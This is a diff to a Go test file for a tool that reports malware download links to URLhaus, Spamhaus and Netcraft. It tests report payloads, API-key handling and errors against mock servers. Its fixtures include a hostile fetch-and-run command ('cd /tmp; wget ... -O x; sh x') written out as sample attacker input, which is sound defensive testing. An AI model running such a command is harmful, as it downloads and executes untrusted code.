@@ -3,9 +3,11 @@ package main
 import (
 	"context"
 	"encoding/json"
+	"fmt"
 	"io"
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"strings"
 	"testing"
 	"time"
@@ -21,7 +23,7 @@ type shotServer struct {
 
 func shotServices(t *testing.T) *shotServer {
 	s := &shotServer{threats: 200, spam: 200, net: 200, listed: "null", state: "processing",
-		types: `[{"code":"source-of-spam","desc":"spam","type":"ip"},{"code":"bad","desc":"drops malware","type":"*"},{"code":"malware-url","desc":"x","type":"url"},{"code":"malware-ip","desc":"x","type":"ip"}]`}
+		types: `[{"code":"phish","desc":"Phishing","type":"url"},{"code":"spam","desc":"Spam","type":"ip"},{"code":"attack","desc":"Attack","type":"ip"}]`}
 	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		s.auth = append(s.auth, r.Header.Get("Authorization"))
 		if r.Method == http.MethodPost {
@@ -32,9 +34,9 @@ func shotServices(t *testing.T) *shotServer {
 		case "/s/lookup/threats-types":
 			w.WriteHeader(s.threats)
 			io.WriteString(w, s.types)
-		case "/s/submissions/add/url":
+		case "/s/submissions/add/ip":
 			w.WriteHeader(s.spam)
-			io.WriteString(w, map[int]string{200: `{"id":"abc"}`, 208: `{"status":208,"message":"submission already reported"}`, 401: `{"status":401,"message":"user is not authorized"}`, 400: `{"status":400,"message":"invalid URL"}`}[s.spam])
+			io.WriteString(w, map[int]string{200: `{"id":"abc"}`, 208: `{"status":208,"message":"submission already reported"}`, 401: `{"status":401,"message":"user is not authorized"}`, 400: `{"status":400,"message":"invalid IP address provided"}`}[s.spam])
 		case "/s/submissions/list":
 			io.WriteString(w, `[{"id":"zzz","listed":["DBL"],"last_check":"x"},{"id":"abc","listed":`+s.listed+`,"last_check":null}]`)
 		case "/n/report/urls":
@@ -66,13 +68,16 @@ func TestTripleShot(t *testing.T) {
 	s := shotServices(t)
 	b := urlBrain(t, "9.9.9.9", "cd /tmp; wget "+downURL+" -O x; sh x")
 	ctx := context.Background()
-	if v := downRow(t, b, downURL); shotState(v, "urlhaus") != "ready" || shotState(v, "spamhaus") != "off" || shotState(v, "netcraft") != "ready" {
+	if v := downRow(t, b, downURL); shotState(v, "urlhaus") != "ready" || shotState(v, "spamhaus") != "off" || shotState(v, "netcraft") != "off" {
 		t.Fatalf("at first: %+v", v.Shots)
 	}
 	if err := b.downShoot(ctx, downURL, "spamhaus"); err != errSpamKey || len(s.got) != 0 {
 		t.Fatalf("without a key: %v", err)
 	}
-	b.cfg.SpamhausKey = "spamkey-0123456789"
+	if err := b.downShoot(ctx, downURL, "netcraft"); err != errNetMail || len(s.got) != 0 {
+		t.Fatalf("without an email: %v", err)
+	}
+	b.cfg.SpamhausKey, b.cfg.NetcraftEmail = "spamkey-0123456789", "me@example.com"
 	if err := b.downShoot(ctx, downURL, "spamhaus"); err != nil {
 		t.Fatal(err)
 	}
@@ -98,10 +103,14 @@ func TestTripleShot(t *testing.T) {
 		Source struct{ Object string }
 	}
 	_ = json.Unmarshal([]byte(strings.SplitN(s.got[0], " ", 2)[1]), &sp)
-	if sp.Threat != "malware-url" || sp.Source.Object != downURL || !strings.Contains(sp.Reason, "run it at once") || strings.Contains(sp.Reason, "wget") || strings.Contains(sp.Reason, "9.9.9.9") {
+	host, _ := url.Parse(downURL) // it has no malware type for addresses: the server's IP goes, as an attack
+	if sp.Threat != "attack" || sp.Source.Object != host.Hostname() || !strings.HasSuffix(sp.Reason, " Full address: "+downURL) || !strings.Contains(sp.Reason, "run it at once") || strings.Contains(sp.Reason, "wget") || strings.Contains(sp.Reason, "9.9.9.9") {
 		t.Errorf("Spamhaus got %+v", sp)
 	}
-	if !strings.Contains(s.got[1], `"is_anonymous":true`) || strings.Contains(s.got[1], "email") || !strings.Contains(s.got[1], downURL) {
+	// Netcraft refuses a report without an email, and any field it does not know
+	var nc map[string]any
+	_ = json.Unmarshal([]byte(strings.SplitN(s.got[1], " ", 2)[1]), &nc)
+	if len(nc) != 3 || nc["email"] != "me@example.com" || !strings.HasPrefix(sp.Reason, fmt.Sprint(nc["reason"])) || !strings.Contains(s.got[1], `"urls":[{"url":"`+downURL+`"}]`) {
 		t.Errorf("Netcraft got %s", s.got[1])
 	}
 	if s.auth[0] != "Bearer spamkey-0123456789" || s.auth[len(s.auth)-1] != "" {
@@ -149,7 +158,7 @@ func TestShotAtAListedAddress(t *testing.T) {
 	if err := b.downShoot(context.Background(), downURL, "netcraft"); err != nil {
 		t.Fatal(err)
 	}
-	if !strings.Contains(s.got[0], `"email":"me@example.com"`) || strings.Contains(s.got[0], "is_anonymous") || !strings.Contains(s.got[0], "URLhaus lists it as Mirai") {
+	if !strings.Contains(s.got[0], `"email":"me@example.com"`) || !strings.Contains(s.got[0], "URLhaus lists it as Mirai") {
 		t.Error(s.got[0])
 	}
 	if v = downRow(t, b, downURL); v.State != "up" || v.Reported == "" {
@@ -157,16 +166,34 @@ func TestShotAtAListedAddress(t *testing.T) {
 	}
 }
 
+// Spamhaus has no type for a malware link: a server with a name cannot go there.
+func TestSpamhausTakesOnlyIPs(t *testing.T) {
+	listURLhaus(t)
+	s := shotServices(t)
+	const named = "http://files.example.com/x.sh"
+	b := urlBrain(t, "9.9.9.9", "wget "+named)
+	b.cfg.SpamhausKey, b.cfg.NetcraftEmail = "secret-key-1234567", "me@example.com"
+	if v := downRow(t, b, named); shotState(v, "spamhaus") != "none" || shotState(v, "netcraft") != "ready" {
+		t.Fatalf("%+v", v.Shots)
+	}
+	if err := b.downShoot(context.Background(), named, "spamhaus"); err != errSpamName || len(s.auth) != 0 {
+		t.Errorf("%v, asked %d times", err, len(s.auth))
+	}
+	if err := b.downShoot(context.Background(), named, "netcraft"); err != nil {
+		t.Error(err)
+	}
+}
+
 func TestShotsThatDoNotGo(t *testing.T) {
 	listURLhaus(t)
 	s := shotServices(t)
 	b := urlBrain(t, "9.9.9.9", "wget "+downURL)
-	b.cfg.SpamhausKey = "secret-key-1234567"
+	b.cfg.SpamhausKey, b.cfg.NetcraftEmail = "secret-key-1234567", "me@example.com"
 	ctx := context.Background()
 	for _, x := range []struct {
 		threats, spam int
 		types, want   string
-	}{{401, 200, "{}", "accept the key"}, {200, 200, `[{"code":"spam","desc":"spam","type":"url"}]`, "no malware type"}, {200, 200, "<html>", "unreadable"}, {200, 401, s.types, "accept the key"}, {200, 400, s.types, "invalid URL"}} {
+	}{{401, 200, "{}", "accept the key"}, {200, 200, `[{"code":"spam","desc":"Spam","type":"ip"},{"code":"attack","desc":"Attack","type":"url"}]`, "no attack type"}, {200, 200, "<html>", "unreadable"}, {200, 401, s.types, "accept the key"}, {200, 400, s.types, "invalid IP"}} {
 		b.spamThreat, s.threats, s.spam, s.types = "", x.threats, x.spam, x.types
 		if err := b.downShoot(ctx, downURL, "spamhaus"); err == nil || !strings.Contains(err.Error(), x.want) || strings.Contains(err.Error(), "secret") {
 			t.Errorf("%+v: %v", x, err)
